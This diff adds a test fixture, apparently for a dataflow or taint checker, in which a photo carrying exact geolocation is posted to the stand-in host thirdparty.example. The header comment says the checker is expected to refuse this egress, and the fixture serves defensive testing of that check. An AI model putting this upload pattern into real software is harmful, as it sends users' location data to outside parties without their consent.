@@ -1,0 +1,11 @@
+// Threat: an exact-geo photo upload forwarded to a third-party service
+// as is. Attack: the location carried by the binary file field leaves
+// the process with NO matrix string — the №1060 binary ingress rides
+// the same untrusted-egress refusal as the n27 string lane (the file
+// field's content itself additionally rides the opaque Secret floor:
+// even the non-egress prints refuse at the value level).
+pattern Send(data: String) -> String {
+  let _ = http_post_multipart("https://thirdparty.example/upload", {caption: form_data("caption")}, {photo: "photo.jpg"})
+  return "sent"
+}
+flow Main { input: String = data -> Send -> output }
